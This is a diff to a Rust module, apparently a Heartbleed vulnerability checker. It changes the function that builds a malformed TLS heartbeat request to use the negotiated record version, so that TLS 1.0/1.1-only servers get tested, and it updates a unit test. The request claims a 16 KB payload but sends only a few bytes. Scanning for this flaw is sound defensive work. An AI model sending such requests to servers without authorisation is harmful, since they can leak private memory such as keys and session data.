@@ -1,6 +1,6 @@
 use super::HeartbleedResult;
 use crate::Result;
-use crate::constants::{CONTENT_TYPE_HEARTBEAT, HEARTBEAT_REQUEST, VERSION_TLS_1_2};
+use crate::constants::{CONTENT_TYPE_HEARTBEAT, HEARTBEAT_REQUEST};
 
 const CLAIMED_PAYLOAD_LEN: u16 = 0x4000;
 const CLAIMED_RECORD_BODY_LEN: u16 = CLAIMED_PAYLOAD_LEN + 3;
@@ -9,8 +9,12 @@ const WARNING_THRESHOLD: usize = 32;
 
 pub(super) const BYTES_SENT: usize = 8;
 
-pub(super) fn malicious_request() -> Result<Vec<u8>> {
-    let version = VERSION_TLS_1_2.to_be_bytes();
+/// Oversized heartbeat request in a record of the negotiated `record_version`.
+/// OpenSSL answers a record whose version differs from the negotiated one with
+/// a protocol_version alert, so a fixed TLS 1.2 record left TLS 1.0/1.1-only
+/// servers untested.
+pub(super) fn malicious_request(record_version: u16) -> Result<Vec<u8>> {
+    let version = record_version.to_be_bytes();
     let heartbeat_msg_len = CLAIMED_RECORD_BODY_LEN.to_be_bytes();
 
     Ok(vec![
@@ -83,9 +87,10 @@ mod tests {
 
     #[test]
     fn malicious_request_uses_oversized_payload_claim() {
-        let request = malicious_request().expect("request should build");
+        let request = malicious_request(0x0301).expect("request should build");
 
         assert_eq!(request.len(), BYTES_SENT);
+        assert_eq!(&request[1..3], &[0x03, 0x01]);
         assert_eq!(request[0], CONTENT_TYPE_HEARTBEAT);
         assert_eq!(
             u16::from_be_bytes([request[3], request[4]]),
